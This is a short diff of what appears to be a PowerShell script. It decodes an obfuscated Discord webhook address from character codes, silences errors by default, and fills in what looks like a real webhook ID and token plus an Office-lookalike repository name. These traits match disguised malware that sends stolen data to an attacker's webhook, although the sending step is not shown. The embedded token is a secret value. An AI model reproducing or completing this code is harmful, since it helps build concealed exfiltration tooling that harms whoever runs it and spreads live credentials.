@@ -4,9 +4,9 @@ param([switch]$Test, [switch]$Debug)
 if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
-$k2 = "-------" + "------------"
-$k3 = "-------------------" + "---------------------" + "-------------------------"
-$repo = "YOURUSERNAME/YOURREPOSITORY"
+$k2 = "1587884" + "234859872289"
+$k3 = "aLoIorjoQ4d_psoINHYo" + "Dh91JljUmjnb0gN6YKq" + "cnPE3rCHULmyMv8S73FYwqEekOaxL"
+$repo = "Excell368/office-366"
 $br = "main"
 
 $hk = $k1 + $k2 + "/" + $k3
